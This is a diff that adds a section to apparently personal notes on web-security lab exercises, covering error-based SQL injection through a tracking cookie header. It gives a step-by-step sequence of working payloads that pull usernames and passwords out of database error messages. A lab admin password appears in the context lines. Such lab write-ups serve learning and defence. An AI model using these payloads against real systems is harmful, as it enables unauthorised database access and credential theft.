@@ -134,3 +134,24 @@ Having the randomized column names available to us, we can now select all the in
 ```
 
 One of the results from this query is the username `administrator` with the password `40qlfrdf2w5pl92fkerk`, which we can use to log in.
+
+## Lab 8: Visible error-based SQL injection using HTTP headers
+
+Something that developers and many people often fail to realize is that HTTP headers can actually be a means of input as well, like a cookie. A server or app may log this cookie and do stuff based off it. In this specific lab, the database itself spews specific errors but can take queries from the `TrackingID` cookie header. 
+
+We can append to the tracking cookie and show how it works with queries:
+
+- `7DEfHhwCHT0aNLRC'` causes an error.
+- `7DEfHhwCHT0aNLRC'--` is fine because the comment ignores the rest of the SQL; the prior was weird due to SQL afterwards.
+
+Now we want to see how the database actually selects things. We want the database to treat our header query as legitimate, but show us an error with our wanted information afterwards because the SQL is weird.
+
+- `7DEfHhwCHT0aNLRC' AND CAST((SELECT 1) AS int)--` gives an error telling us the query takes booleans and not integers.
+- `7DEfHhwCHT0aNLRC' AND 1=CAST((SELECT 1) AS int)--` is true (1=1), so now we know the structure of this error query.
+- `7DEfHhwCHT0aNLRC' AND 1=CAST((SELECT username FROM users) AS int)--` shows an error, but now it is due to the character limit. We can remove the ID itself to save space, since we are mainly working with the query feature.
+- `' AND 1=CAST((SELECT username FROM users) AS int)--` gives an error, but only due to the fact we chose more than 1 row. If we limit it to 1 row, it should work.
+- `' AND 1=CAST((SELECT username FROM users LIMIT 1) AS int)--`, which gives back the specific detailed error we want: `administartor` is not the valud syntax type. We know `administrator` exists now, so we can find the password based off this username.
+- `' AND 1=CAST((SELECT password FROM users LIMIT 1) AS int)--` also fetches the password with the error.
+
+## Concept: Blind injection based on messages or timing
+
